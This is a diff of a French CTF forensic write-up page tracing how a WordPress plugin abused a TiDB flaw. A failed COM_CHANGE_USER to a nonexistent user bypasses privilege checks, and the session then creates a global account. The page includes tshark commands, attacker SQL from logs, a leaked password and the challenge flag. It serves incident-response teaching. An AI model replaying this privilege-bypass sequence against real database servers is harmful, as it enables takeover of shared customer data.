@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>tidb ayayay</h1>
-      <p class="article-deck">Une enquête SOC sur un cluster TiDB partagé : capture réseau, logs serveur et image ext4 pour identifier un principal global non provisionné.</p>
+      <p class="article-deck" data-lang-deck="fr">Une enquête SOC sur un cluster TiDB partagé : capture réseau, logs serveur et image ext4 pour identifier un principal global non provisionné.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>Thornwick Sites hosts WordPress/WooCommerce websites. Each site has a database on SiteDB, a shared TiDB cluster. Every site gets a dedicated account (su&lt;n&gt;) that should only have rights on its own schema (sdb&lt;n&gt;). Customers…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>17 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>19 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#vue-densemble-de-la-chaine-dattaque">Vue d&rsquo;ensemble de la chaîne d&rsquo;attaque</a></li><li><a href="#etape-1-le-signal-de-depart-le-rapport-grant-drift">Étape 1 — Le signal de départ : le rapport grant-drift</a></li><li><a href="#etape-2-retrouver-la-creation-du-principal-dans-tidblog">Étape 2 — Retrouver la création du principal dans tidb.log</a></li><li><a href="#etape-3-lire-le-pcap-mysql-avec-tshark">Étape 3 — Lire le pcap MySQL avec tshark</a><ul class="toc-list"><li><a href="#le-motif-dexploitation-com_change_user-echoue">Le motif d&rsquo;exploitation : COM_CHANGE_USER échoué</a></li><li><a href="#flux-1554-conn-2100668-creation-de-wc_cache_sync">Flux 1554 (conn 2100668) : création de wc_cache_sync</a></li></ul></li><li><a href="#etape-4-comprendre-le-defaut-tidb-et-la-premiere-execution-hors-privileges">Étape 4 — Comprendre le défaut TiDB et la première exécution hors privilèges</a><ul class="toc-list"><li><a href="#le-mecanisme-du-bug">Le mécanisme du bug</a></li><li><a href="#chronologie-des-quatre-tentatives">Chronologie des quatre tentatives</a></li><li><a href="#le-flux-1072-conn-2099704-en-detail">Le flux 1072 (conn 2099704) en détail</a></li></ul></li><li><a href="#etape-5-identifier-le-client-responsable">Étape 5 — Identifier le client responsable</a><ul class="toc-list"><li><a href="#comment-le-code-php-a-ete-introduit">Comment le code PHP a été introduit</a></li></ul></li><li><a href="#etape-6-ce-que-le-principal-non-autorise-a-modifie">Étape 6 — Ce que le principal non autorisé a modifié</a></li><li><a href="#les-quatre-reponses">Les quatre réponses</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li><li><a href="#scripts-et-notes">Scripts et notes</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-compte-global-qui-naurait-pas-du-exister">Un compte global qui n&rsquo;aurait pas dû exister</a></li><li><a href="#retrouver-la-connexion-2100668-dans-la-capture">Retrouver la connexion 2100668 dans la capture</a></li><li><a href="#com_change_user-rate-session-qui-part-en-vrille">COM_CHANGE_USER raté, session qui part en vrille</a></li><li><a href="#pourquoi-un-echec-dauthentification-ouvre-tous-les-droits">Pourquoi un échec d&rsquo;authentification ouvre tous les droits</a></li><li><a href="#quatre-tentatives-une-premiere-requete-hors-privileges">Quatre tentatives, une première requête hors privilèges</a></li><li><a href="#qui-se-cache-derriere-su_2598">Qui se cache derrière su_2598 ?</a></li><li><a href="#ce-que-wc_cache_sync-a-reellement-modifie">Ce que wc_cache_sync a réellement modifié</a></li><li><a href="#les-quatre-reponses-et-le-flag">Les quatre réponses et le flag</a></li><li><a href="#le-script-qui-rejoue-toute-lanalyse">Le script qui rejoue toute l&rsquo;analyse</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-global-account-that-should-never-have-existed">A global account that should never have existed</a></li><li><a href="#en-mapping-connection-2100668-back-to-the-capture">Mapping connection 2100668 back to the capture</a></li><li><a href="#en-a-failed-com_change_user-and-a-session-gone-sideways">A failed COM_CHANGE_USER, and a session gone sideways</a></li><li><a href="#en-why-a-failed-authentication-hands-over-every-privilege">Why a failed authentication hands over every privilege</a></li><li><a href="#en-four-attempts-one-first-out-of-privilege-query">Four attempts, one first out-of-privilege query</a></li><li><a href="#en-who-is-behind-su_2598">Who is behind su_2598?</a></li><li><a href="#en-what-wc_cache_sync-actually-changed">What wc_cache_sync actually changed</a></li><li><a href="#en-the-four-answers-and-the-flag">The four answers and the flag</a></li><li><a href="#en-the-script-that-replays-the-analysis">The script that replays the analysis</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#vue-densemble-de-la-chaine-dattaque">Vue d&rsquo;ensemble de la chaîne d&rsquo;attaque</a></li><li><a href="#etape-1-le-signal-de-depart-le-rapport-grant-drift">Étape 1 — Le signal de départ : le rapport grant-drift</a></li><li><a href="#etape-2-retrouver-la-creation-du-principal-dans-tidblog">Étape 2 — Retrouver la création du principal dans tidb.log</a></li><li><a href="#etape-3-lire-le-pcap-mysql-avec-tshark">Étape 3 — Lire le pcap MySQL avec tshark</a><ul class="toc-list"><li><a href="#le-motif-dexploitation-com_change_user-echoue">Le motif d&rsquo;exploitation : COM_CHANGE_USER échoué</a></li><li><a href="#flux-1554-conn-2100668-creation-de-wc_cache_sync">Flux 1554 (conn 2100668) : création de wc_cache_sync</a></li></ul></li><li><a href="#etape-4-comprendre-le-defaut-tidb-et-la-premiere-execution-hors-privileges">Étape 4 — Comprendre le défaut TiDB et la première exécution hors privilèges</a><ul class="toc-list"><li><a href="#le-mecanisme-du-bug">Le mécanisme du bug</a></li><li><a href="#chronologie-des-quatre-tentatives">Chronologie des quatre tentatives</a></li><li><a href="#le-flux-1072-conn-2099704-en-detail">Le flux 1072 (conn 2099704) en détail</a></li></ul></li><li><a href="#etape-5-identifier-le-client-responsable">Étape 5 — Identifier le client responsable</a><ul class="toc-list"><li><a href="#comment-le-code-php-a-ete-introduit">Comment le code PHP a été introduit</a></li></ul></li><li><a href="#etape-6-ce-que-le-principal-non-autorise-a-modifie">Étape 6 — Ce que le principal non autorisé a modifié</a></li><li><a href="#les-quatre-reponses">Les quatre réponses</a></li><li><a href="#pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</a></li><li><a href="#scripts-et-notes">Scripts et notes</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-compte-global-qui-naurait-pas-du-exister">Un compte global qui n&rsquo;aurait pas dû exister</a></li><li><a href="#retrouver-la-connexion-2100668-dans-la-capture">Retrouver la connexion 2100668 dans la capture</a></li><li><a href="#com_change_user-rate-session-qui-part-en-vrille">COM_CHANGE_USER raté, session qui part en vrille</a></li><li><a href="#pourquoi-un-echec-dauthentification-ouvre-tous-les-droits">Pourquoi un échec d&rsquo;authentification ouvre tous les droits</a></li><li><a href="#quatre-tentatives-une-premiere-requete-hors-privileges">Quatre tentatives, une première requête hors privilèges</a></li><li><a href="#qui-se-cache-derriere-su_2598">Qui se cache derrière su_2598 ?</a></li><li><a href="#ce-que-wc_cache_sync-a-reellement-modifie">Ce que wc_cache_sync a réellement modifié</a></li><li><a href="#les-quatre-reponses-et-le-flag">Les quatre réponses et le flag</a></li><li><a href="#le-script-qui-rejoue-toute-lanalyse">Le script qui rejoue toute l&rsquo;analyse</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-global-account-that-should-never-have-existed">A global account that should never have existed</a></li><li><a href="#en-mapping-connection-2100668-back-to-the-capture">Mapping connection 2100668 back to the capture</a></li><li><a href="#en-a-failed-com_change_user-and-a-session-gone-sideways">A failed COM_CHANGE_USER, and a session gone sideways</a></li><li><a href="#en-why-a-failed-authentication-hands-over-every-privilege">Why a failed authentication hands over every privilege</a></li><li><a href="#en-four-attempts-one-first-out-of-privilege-query">Four attempts, one first out-of-privilege query</a></li><li><a href="#en-who-is-behind-su_2598">Who is behind su_2598?</a></li><li><a href="#en-what-wc_cache_sync-actually-changed">What wc_cache_sync actually changed</a></li><li><a href="#en-the-four-answers-and-the-flag">The four answers and the flag</a></li><li><a href="#en-the-script-that-replays-the-analysis">The script that replays the analysis</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,60 +111,20 @@
     <button class="flag-copy" type="button" data-copy="shellmates{C-739904_2099704_st-ac73d0_69691}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="contexte-et-enonce">Contexte et énoncé</h2>
-<p>Thornwick Sites héberge des sites WordPress/WooCommerce. Chaque site possède
-une base sur <strong>SiteDB</strong>, un cluster TiDB partagé. Chaque site a un compte
-dédié (<code>su_&lt;n&gt;</code>) qui ne doit avoir de droits que sur son propre schéma
-(<code>sdb_&lt;n&gt;</code>). Les clients sont administrateurs de leur WordPress et peuvent
-donc installer des plugins, lesquels exécutent du PHP dans le conteneur du
-site.</p>
-<p>Le contrôle horaire de dérive des privilèges (<code>grant-drift</code>) a trouvé un
-principal non provisionné, <code>wc_cache_sync@%</code>, avec des privilèges <strong>globaux</strong>.
-Le SOC a conservé :</p>
+      <div class="article-body" data-lang-body="fr">
+<p>Thornwick Sites héberge des sites WordPress/WooCommerce. Chaque site possède une base sur <strong>SiteDB</strong>, un cluster TiDB partagé. Chaque site a un compte dédié (<code>su_&lt;n&gt;</code>) qui ne doit avoir de droits que sur son propre schéma (<code>sdb_&lt;n&gt;</code>). Les clients sont administrateurs de leur WordPress et peuvent donc installer des plugins, lesquels exécutent du PHP dans le conteneur du site.</p>
+<p>Le contrôle horaire de dérive des privilèges (<code>grant-drift</code>) a trouvé un principal non provisionné, <code>wc_cache_sync@%</code>, avec des privilèges <strong>globaux</strong>. Le SOC a conservé :</p>
 <ul>
-<li>une capture complète de 45 minutes du port SQL de <code>sitedb-sql-1</code>
-  (<code>sitedb-sql-1-span-20261216T1748Z.pcapng</code>, 464 991 paquets) ;</li>
+<li>une capture complète de 45 minutes du port SQL de <code>sitedb-sql-1</code> (<code>sitedb-sql-1-span-20261216T1748Z.pcapng</code>, 464 991 paquets) ;</li>
 <li><code>tidb.log</code> du nœud SQL ;</li>
 <li>les logs d&rsquo;accès nginx des quatre nœuds d&rsquo;hébergement ;</li>
 <li>les journaux de provisioning, de vérification des identifiants, de backup ;</li>
 <li>le rapport <code>grant-drift</code> et l&rsquo;inventaire des sites/comptes de service.</li>
 </ul>
-<p>Le brief <code>CASE-HANDOFF.md</code> demande quatre éléments :</p>
-<ol>
-<li>le <strong>client responsable</strong> (<code>customer_id</code>) ;</li>
-<li>le <strong>connection ID TiDB</strong> de la première exécution d&rsquo;une requête non
-   autorisée par les droits du client (<code>connection_id</code>) ;</li>
-<li>le <strong>site altéré</strong> (<code>site_id</code>) dont la configuration stockée a été modifiée
-   via le principal non autorisé ;</li>
-<li>la <strong>cause racine</strong> : le numéro d&rsquo;issue TiDB amont du défaut produit
-   (sans CVE), tel qu&rsquo;indiqué dans les release notes publiques.</li>
-</ol>
-<p>Format du flag :</p>
+<p>Le brief <code>CASE-HANDOFF.md</code> demande quatre éléments : le <strong>client responsable</strong> (<code>customer_id</code>), le <strong>connection ID TiDB</strong> de la première exécution d&rsquo;une requête non autorisée par les droits du client (<code>connection_id</code>), le <strong>site altéré</strong> (<code>site_id</code>) dont la configuration stockée a été modifiée via le principal non autorisé, et la <strong>cause racine</strong>, c&rsquo;est-à-dire le numéro d&rsquo;issue TiDB amont du défaut produit (sans CVE), tel qu&rsquo;indiqué dans les release notes publiques. Le flag attendu a le format :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{&lt;customer_id&gt;_&lt;connection_id&gt;_&lt;site_id&gt;_&lt;issue_number&gt;}</code></pre></div>
-<h2 id="vue-densemble-de-la-chaine-dattaque">Vue d&rsquo;ensemble de la chaîne d&rsquo;attaque</h2>
-<p>L&rsquo;histoire reconstituée est la suivante :</p>
-<ol>
-<li>Le client <strong>C-739904 (Corvane Studio)</strong> exploite l&rsquo;administration de ses
-   deux sites WordPress (<code>corvanestudio.test</code> et <code>corvanestudioportfolio.test</code>)
-   depuis l&rsquo;adresse <code>198.51.100.73</code> pour installer et activer un plugin
-   <code>perf-cache-tools</code>.</li>
-<li>Ce plugin expose des endpoints REST (<code>/wp-json/pct/v1/diag</code> et
-   <code>/wp-json/pct/v1/sync</code>) qui exécutent des requêtes SQL avec les
-   identifiants de base du site (<code>su_2598</code> pour le premier site).</li>
-<li>Il exploite un défaut TiDB : envoyer un <code>COM_CHANGE_USER</code> vers un compte
-   inexistant (<code>nx_*</code>) après s&rsquo;être authentifié avec <code>su_2598</code> laisse la
-   connexion dans un état de session incohérent. Les contrôles de privilèges
-   sont alors contournés et la même connexion peut exécuter des commandes
-   globales (<code>SET GLOBAL</code>, <code>CREATE USER</code>, <code>GRANT ALL ... ON *.*</code>).</li>
-<li>Le 18:06:02 UTC, sur la connexion <strong>2100668</strong>, le plugin crée
-   <code>wc_cache_sync@%</code> et lui donne <code>ALL PRIVILEGES ON *.* WITH GRANT OPTION</code>.</li>
-<li>Depuis le second site du même client (<code>corvanestudioportfolio.test</code>,
-   conteneur <code>10.84.17.90</code>), le plugin se reconnecte avec ce principal global
-   pour inventorier les schémas, exfiltrer des données de commandes et
-   modifier la configuration WooCommerce d&rsquo;un autre client.</li>
-</ol>
-<h2 id="etape-1-le-signal-de-depart-le-rapport-grant-drift">Étape 1 — Le signal de départ : le rapport <code>grant-drift</code></h2>
+<h2 id="un-compte-global-qui-naurait-pas-du-exister">Un compte global qui n&rsquo;aurait pas dû exister</h2>
+<p>Je commence par le signal qui a déclenché l&rsquo;enquête, le rapport <code>grant-drift</code> :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>cat<span class="w"> </span>evidence/grant-drift/grant-drift-20261216T1834Z.json</code></pre></div>
 <p>Extrait :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
@@ -185,13 +145,10 @@ Le SOC a conservé :</p>
 <span class="w">    </span><span class="p">}</span>
 <span class="w">  </span><span class="p">]</span>
 <span class="p">}</span></code></pre></div>
-<p>Le rapport donne déjà l&rsquo;heure clé : <code>password_last_changed_utc =
-2026-12-16 18:06:02</code>. L&rsquo;inventaire <code>service-accounts.csv</code> confirme que
-<code>wc_cache_sync</code> n&rsquo;est pas un compte de service légitime.</p>
-<h2 id="etape-2-retrouver-la-creation-du-principal-dans-tidblog">Étape 2 — Retrouver la création du principal dans <code>tidb.log</code></h2>
-<p>On cherche <code>wc_cache_sync</code> dans le journal du nœud SQL :</p>
+<p>Le rapport livre déjà une heure précise : <code>password_last_changed_utc = 2026-12-16 18:06:02</code>. L&rsquo;inventaire <code>service-accounts.csv</code> confirme que <code>wc_cache_sync</code> n&rsquo;est pas un compte de service légitime : il n&rsquo;a rien à faire dans le cluster, et son nom évoque pourtant un cache WordPress anodin.</p>
+<p>Je cherche alors sa création dans le journal du nœud SQL :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>grep<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;wc_cache_sync&#39;</span><span class="w"> </span>evidence/sitedb-sql-1/tidb.log</code></pre></div>
-<p>On trouve deux lignes « CRUCIAL OPERATION » :</p>
+<p>Deux lignes « CRUCIAL OPERATION » sortent, toutes deux sur la même connexion :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[... 18:06:02.605 +00:00] [INFO] [session.go:4322] [&quot;CRUCIAL OPERATION&quot;]
   [conn=2100668] [schemaVersion=876]
   [&quot;secure text&quot;=&quot;create user {wc_cache_sync@% password = ***}&quot;] [user=]
@@ -200,59 +157,39 @@ Le SOC a conservé :</p>
   [conn=2100668] [schemaVersion=876]
   [&quot;secure text&quot;=&quot;GRANT ALL PRIVILEGES ON *.* TO &#39;wc_cache_sync&#39;@&#39;%&#39; WITH GRANT OPTION&quot;]
   [user=]</code></pre></div>
-<p>Deux détails sautent aux yeux :</p>
-<ul>
-<li>la connexion <strong>2100668</strong> a exécuté <code>CREATE USER</code> puis <code>GRANT ALL ... ON *.*
-  WITH GRANT OPTION</code> ;</li>
-<li>le champ <code>[user=]</code> est <strong>vide</strong>, alors que les opérations légitimes
-  affichent <code>[user=svc_siteprov@10.84.22.40]</code> par exemple.</li>
-</ul>
-<p>Il faut retrouver à qui appartient la connexion 2100668 et comment elle a
-obtenu ce pouvoir.</p>
-<h2 id="etape-3-lire-le-pcap-mysql-avec-tshark">Étape 3 — Lire le pcap MySQL avec <code>tshark</code></h2>
-<p>Le trafic MySQL des sites clients est en clair (le pcap contient les requêtes
-et les réponses). Attention au fuseau horaire d&rsquo;affichage : <code>capinfos</code> peut
-afficher les heures en heure locale (CET, <code>+01:00</code>) et donner l&rsquo;impression
-d&rsquo;un décalage d&rsquo;une heure avec les logs ; le pcap et tous les logs sont bien
-en UTC. On utilise donc <code>frame.time_utc</code> dans <code>tshark</code>. On peut extraire les
-champs MySQL :</p>
+<p>La connexion <strong>2100668</strong> a donc exécuté <code>CREATE USER</code> puis <code>GRANT ALL ... ON *.* WITH GRANT OPTION</code>. Un détail m&rsquo;interpelle tout de suite : le champ <code>[user=]</code> est <strong>vide</strong>, alors que les opérations légitimes affichent par exemple <code>[user=svc_siteprov@10.84.22.40]</code>. À qui appartient cette connexion, et comment a-t-elle pu obtenir ce pouvoir ?</p>
+<h2 id="retrouver-la-connexion-2100668-dans-la-capture">Retrouver la connexion 2100668 dans la capture</h2>
+<p>Le trafic MySQL des sites clients circule en clair dans le pcap : on y voit aussi bien les requêtes que les réponses. Un piège d&rsquo;affichage guette cependant : <code>capinfos</code> peut montrer les heures en heure locale (CET, <code>+01:00</code>), ce qui donne l&rsquo;impression d&rsquo;une heure de décalage avec les logs. Le pcap et tous les logs sont en UTC ; j&rsquo;utilise donc systématiquement <code>frame.time_utc</code> dans <code>tshark</code>.</p>
+<p>J&rsquo;extrais les champs MySQL intéressants :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>evidence/sitedb-mirror/sitedb-sql-1-span-20261216T1748Z.pcapng<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-Y<span class="w"> </span><span class="s1">&#39;mysql&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>ip.dst<span class="w"> </span>-e<span class="w"> </span>mysql.command<span class="w"> </span>-e<span class="w"> </span>mysql.thread_id<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>mysql.user<span class="w"> </span>-e<span class="w"> </span>mysql.schema<span class="w"> </span>-e<span class="w"> </span>mysql.query<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>mysql.response_code<span class="w"> </span>-e<span class="w"> </span>mysql.error_code<span class="w"> </span>-e<span class="w"> </span>mysql.error.message</code></pre></div>
-<p>Le message d&rsquo;accueil du serveur contient le <strong>Thread ID</strong> MySQL, c&rsquo;est-à-dire
-le connection ID TiDB (<code>mysql.thread_id</code>). On peut donc mapper chaque
-<code>[conn=NNNN]</code> de <code>tidb.log</code> vers un flux TCP (<code>tcp.stream</code>) du pcap. Par
-exemple :</p>
+<p>Le message d&rsquo;accueil du serveur contient le <strong>Thread ID</strong> MySQL, autrement dit le connection ID TiDB (<code>mysql.thread_id</code>). C&rsquo;est lui qui permet de faire le lien entre un <code>[conn=NNNN]</code> de <code>tidb.log</code> et un flux TCP du pcap. Pour 2100668 :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.server_greeting&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>ip.dst<span class="w"> </span>-e<span class="w"> </span>mysql.thread_id<span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span><span class="m">2100668</span></code></pre></div>
-<p>Donne :</p>
+<p>Résultat :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>175285  2026-12-16T18:06:02.597097Z  1554  10.84.22.11  3306  10.84.17.43  32787  2100668</code></pre></div>
-<p>La connexion 2100668 est le flux TCP 1554, venant de <code>10.84.17.43</code>.</p>
-<h3 id="le-motif-dexploitation-com_change_user-echoue">Le motif d&rsquo;exploitation : <code>COM_CHANGE_USER</code> échoué</h3>
-<p>En cherchant les commandes MySQL <code>COM_CHANGE_USER</code> (command 17) vers des
-comptes inexistants <code>nx_*</code>, on trouve exactement quatre tentatives, toutes
-depuis <code>10.84.17.43</code> :</p>
+<p>La connexion 2100668 correspond au flux TCP 1554, qui arrive de <code>10.84.17.43</code>. Je remarque au passage que la source n&rsquo;est pas l&rsquo;adresse d&rsquo;un service d&rsquo;administration (<code>10.84.22.x</code>) mais celle d&rsquo;un conteneur client.</p>
+<h2 id="com_change_user-rate-session-qui-part-en-vrille">COM_CHANGE_USER raté, session qui part en vrille</h2>
+<p>En filtrant les commandes MySQL <code>COM_CHANGE_USER</code> (commande 17) vers des comptes inexistants <code>nx_*</code>, je trouve exactement quatre tentatives, toutes provenant de <code>10.84.17.43</code> :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.command==17 &amp;&amp; mysql.user contains &quot;nx_&quot;&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>mysql.user</code></pre></div>
-<p>Résultat :</p>
+<p>Sortie :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>689   17:55:41.643  nx_c472711c22e32479
 1072  18:00:22.165  nx_9fc744be602abd68
 1205  18:01:53.372  nx_cba67bd13590e29e
 1554  18:06:02.598  nx_f51200a450364e18</code></pre></div>
-<p>Ces quatre flux correspondent respectivement aux connexions TiDB <code>2098938</code>,
-<code>2099704</code>, <code>2099970</code> et <code>2100668</code>.</p>
-<h3 id="flux-1554-conn-2100668-creation-de-wc_cache_sync">Flux 1554 (conn 2100668) : création de <code>wc_cache_sync</code></h3>
-<p>En filtrant sur ce flux :</p>
+<p>Ces quatre flux correspondent respectivement aux connexions TiDB <code>2098938</code>, <code>2099704</code>, <code>2099970</code> et <code>2100668</code>. En regardant de plus près le flux 1554, celui qui crée <code>wc_cache_sync</code> :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;tcp.stream==1554 &amp;&amp; (mysql.command || mysql.login_request || mysql.server_greeting || mysql.response_code || mysql.error_code)&#39;</span><span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>mysql.command<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>mysql.user<span class="w"> </span>-e<span class="w"> </span>mysql.schema<span class="w"> </span>-e<span class="w"> </span>mysql.query<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span>-e<span class="w"> </span>mysql.response_code<span class="w"> </span>-e<span class="w"> </span>mysql.error_code<span class="w"> </span>-e<span class="w"> </span>mysql.error.message</code></pre></div>
-<p>On obtient la séquence clé :</p>
+<p>J&rsquo;obtiens la séquence suivante :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>175287 18:06:02.597245  login_request  user=su_2598 schema=sdb_2598
 175289 18:06:02.598      response 0x00 (OK)
 175290 18:06:02.598749  cmd=17 (COM_CHANGE_USER) user=nx_f51200a450364e18 schema=sdb_2598
@@ -264,46 +201,19 @@ depuis <code>10.84.17.43</code> :</p>
 175295 18:06:02.630457      response 0x00 (OK)
 175296 18:06:02.630922  cmd=3  SELECT User, Host, plugin FROM mysql.user WHERE User = &#39;wc_cache_sync&#39;
 175297 18:06:02.632843      response (rows)</code></pre></div>
-<p>La connexion s&rsquo;était authentifiée avec les identifiants du site
-<code>corvanestudio.test</code> : <code>su_2598</code> / schéma <code>sdb_2598</code>. Juste après, un
-<code>COM_CHANGE_USER</code> vers un utilisateur inexistant échoue (<code>Access denied</code>,
-errno 1045). Puis, <strong>sur la même connexion</strong>, les commandes <code>CREATE USER</code> et
-<code>GRANT ALL ON *.*</code> réussissent.</p>
-<p>Le principal <code>wc_cache_sync</code> dispose maintenant de tous les privilèges
-globaux, avec <code>GRANT OPTION</code>, et son mot de passe est visible dans la requête
-en clair (<code>Ch-UUD6w36k6tb6UyrvIB4MF</code>, mot de passe à considérer comme
-compromis). Une nouvelle connexion (stream 1555, frame 175307) se connecte
-immédiatement en tant que <code>wc_cache_sync</code> et exécute <code>SELECT CURRENT_USER()</code>,
-ce qui montre que le compte est opérationnel.</p>
-<h2 id="etape-4-comprendre-le-defaut-tidb-et-la-premiere-execution-hors-privileges">Étape 4 — Comprendre le défaut TiDB et la première exécution hors privilèges</h2>
-<h3 id="le-mecanisme-du-bug">Le mécanisme du bug</h3>
-<p>Dans MySQL, <code>COM_CHANGE_USER</code> permet de changer d&rsquo;utilisateur sur une
-connexion existante. Dans les versions TiDB affectées, le gestionnaire de
-connexion modifie l&rsquo;utilisateur courant et ferme/remplace le contexte de
-session <strong>avant</strong> de terminer l&rsquo;authentification. Si l&rsquo;authentification du
-nouvel utilisateur échoue (ici, utilisateur inexistant <code>nx_*</code>), TiDB renvoie
-bien une erreur 1045 au client mais ne restaure pas l&rsquo;ancien état de session.
-La connexion reste dans un état incohérent ; le contexte utilisateur est vide
-(les logs <code>tidb.log</code> montrent <code>[user=]</code>) et les contrôles de privilèges
-subséquents sont contournés.</p>
-<p>La preuve directe du bug est aussi visible dans le premier essai : après un
-<code>COM_CHANGE_USER</code> refusé, la requête <code>SELECT CURRENT_USER()</code> échoue avec
-<code>[err=..."Missing session variable when eval builtin"]</code> (frame 70994/70995,
-conn 2098938), ce qui montre que les variables de session utilisateur ne sont
-plus initialisées.</p>
